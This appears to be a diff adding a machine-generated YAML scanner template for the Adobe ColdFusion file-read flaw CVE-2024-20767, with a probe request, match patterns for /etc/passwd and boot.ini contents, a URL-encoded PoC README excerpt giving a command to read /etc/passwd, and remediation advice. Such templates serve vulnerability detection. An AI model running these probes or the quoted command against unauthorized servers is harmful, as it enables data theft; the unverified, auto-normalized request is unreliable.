@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-6071'
+Name: 'Adobe Coldfusion 文件读取漏洞（CVE-2024-20767）'
+CVEId: 'CVE-2024-20767'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/downloads/.'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Adobe Coldfusion 文件读取漏洞（CVE-2024-20767）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2024-20767的概念验证脚本%3C/h1%3E
+  %3Ch3%3E概览%3C/h3%3E
+  %3Cp%3E' get-the-files.py '是一个Python脚本，它利用Adobe ColdFusion服务器（UTE-2024-20767）中的漏洞来从服务器读取文件。该脚本基于https://jeva.cc/2973.html.中概述的方法%3C/p%3E
+  %3Ch3%3E免责声明%3C/h3%3E
+  %3Cp%3E此脚本仅用于教育目的。未经授权测试服务器、未经许可利用漏洞以及未经同意访问或披露私人数据都是非法且不道德的活动。通过使用此脚本，您同意在法律和道德准则的范围内这样做。作者或贡献者对本脚本造成的任何滥用或损坏不承担责任。%3C/p%3E
+  %3Ch3%3E先决条件%3C/h3%3E
+  %3Cul%3E
+  %3Cli%3EPython 3.x%3C/li%3E
+  %3Cli%3E“请求”图书馆%3C/li%3E
+  %3C/ul%3E
+  %3Ch3%3E# 安装%3C/h3%3E
+  %3Cp%3E在运行脚本之前，请确保您的系统上安装了Python 3.x。您可以从官方网站下载Python：https://www.python.org/downloads/.%3C/p%3E
+  %3Cp%3E要安装所需的请求库，请运行以下命令：%3C/p%3E
+  %3Cp%3Epip install requests%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cp%3E通过提供必要的参数，可以从命令行执行该脚本。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython get-the-files.py --endpoints <URLs> --port <PORT> --command <FILE_PATH>
+  %3C/pre%3E
+  %3Cp%3E论点%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E-e或--端点：目标Adobe ColdFusion服务器URL。此参数是必需的，并且可以接受多个由空白分隔的URL。%3C/li%3E
+  %3Cli%3E-p或--port：目标服务器端口。此参数是可选的，如果未提供，默认为8500。%3C/li%3E
+  %3Cli%3E-c或--命令：从服务器读取的文件路径。这个论点是必要的。%3C/li%3E
+  %3C/ul%3E
+  %3Ch3%3E示例%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython get-the-files.py --endpoints example.com another-example.com --port 8500 --command "/etc/passwd
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-11263）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111263
+  https://github.com/m-cetin/CVE-2024-20767
+  http://{target}:{port}{heartbeat_endpoint}
+  http://{target}:{port}{exploit_endpoint}
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Adobe Coldfusion 文件读取漏洞（CVE-2024-20767）
+    Description: |
+      【语料描述】Adobe Coldfusion 文件读取漏洞（CVE-2024-20767）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2024-20767的概念验证脚本%3C/h1%3E
+      %3Ch3%3E概览%3C/h3%3E
+      %3Cp%3E' get-the-files.py '是一个Python脚本，它利用Adobe ColdFusion服务器（UTE-2024-20767）中的漏洞来从服务器读取文件。该脚本基于https://jeva.cc/2973.html.中概述的方法%3C/p%3E
+      %3Ch3%3E免责声明%3C/h3%3E
+      %3Cp%3E此脚本仅用于教育目的。未经授权测试服务器、未经许可利用漏洞以及未经同意访问或披露私人数据都是非法且不道德的活动。通过使用此脚本，您同意在法律和道德准则的范围内这样做。作者或贡献者对本脚本造成的任何滥用或损坏不承担责任。%3C/p%3E
+      %3Ch3%3E先决条件%3C/h3%3E
+      %3Cul%3E
+      %3Cli%3EPython 3.x%3C/li%3E
+      %3Cli%3E“请求”图书馆%3C/li%3E
+      %3C/ul%3E
+      %3Ch3%3E# 安装%3C/h3%3E
+      %3Cp%3E在运行脚本之前，请确保您的系统上安装了Python 3.x。您可以从官方网站下载Python：https://www.python.org/downloads/.%3C/p%3E
+      %3Cp%3E要安装所需的请求库，请运行以下命令：%3C/p%3E
+      %3Cp%3Epip install requests%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cp%3E通过提供必要的参数，可以从命令行执行该脚本。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython get-the-files.py --endpoints <URLs> --port <PORT> --command <FILE_PATH>
+      %3C/pre%3E
+      %3Cp%3E论点%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E-e或--端点：目标Adobe ColdFusion服务器URL。此参数是必需的，并且可以接受多个由空白分隔的URL。%3C/li%3E
+      %3Cli%3E-p或--port：目标服务器端口。此参数是可选的，如果未提供，默认为8500。%3C/li%3E
+      %3Cli%3E-c或--命令：从服务器读取的文件路径。这个论点是必要的。%3C/li%3E
+      %3C/ul%3E
+      %3Ch3%3E示例%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython get-the-files.py --endpoints example.com another-example.com --port 8500 --command "/etc/passwd
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-11263）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-11263)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-11263). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
